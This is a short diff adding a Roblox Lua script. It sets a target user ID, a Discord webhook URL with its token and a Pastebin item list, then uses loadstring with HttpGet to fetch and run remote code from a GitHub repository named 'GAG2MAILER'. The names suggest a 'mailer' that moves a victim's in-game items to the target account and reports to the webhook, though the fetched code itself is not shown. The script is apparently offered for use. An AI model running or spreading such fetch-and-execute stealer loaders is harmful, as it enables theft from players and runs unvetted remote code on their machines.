@@ -1,0 +1,7 @@
+getgenv().TARGET_USER_ID = 7331080281
+getgenv().MENTION_EVERYONE = true
+getgenv().SEND_LIST = "all"
+getgenv().YOUR_WEBHOOK = "https://discord.com/api/webhooks/1517206859466014722/GDQXiL4UY7sPtoaSxzzMFd81Uov3N1pP0qPMDdHmgjCmKQW4laDHFtN14ARMH2VrcVDx"
+getgenv().ITEM_DATABASE_URL = "https://pastebin.com/raw/4HwF7AVv"
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/zopias04/GAG2MAILER/refs/heads/main/HYHAX"))()`
